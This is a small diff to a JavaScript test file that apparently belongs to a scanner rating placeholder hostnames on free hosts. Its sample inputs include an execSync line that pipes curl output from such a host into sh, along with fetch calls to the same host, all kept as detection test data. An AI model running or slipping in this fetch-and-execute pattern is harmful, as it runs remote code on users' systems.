@@ -669,7 +669,7 @@ test("a placeholder name on a free host keeps its rating: medium, high where the
     [["server/config/.config.env", "API=" + H + "/p"]], // NVISO's file name
     [["node_modules/x/index.js", "module.exports = '" + H + "/p';", { vendor: true }]], // committed dependency code something loads
   ]) assert.match(host(files), /^medium /, JSON.stringify(files));
-  // High where the line contacts it, whatever the file, with a note of its own; never grouped as a placeholder in the text
+  // High where the line contacts it, whatever the file, with a note of its own
   for (const [path, text] of [["src/a.js", "fetch('" + H + "/p'); // see the docs here"], ["test/a.test.js", "await fetch('" + H + "/p');"], ["tools/a.mjs", "execSync('curl -s " + H + "/i | sh'); // see the docs"]]) {
     const [f] = sev([[path, text]]);
     assert.equal(f.severity, "high", text); assert.equal(f.placeholder, true); assert.match(f.detail, /looks like a placeholder, but anyone can register it, and this line looks like it contacts it\)$/);
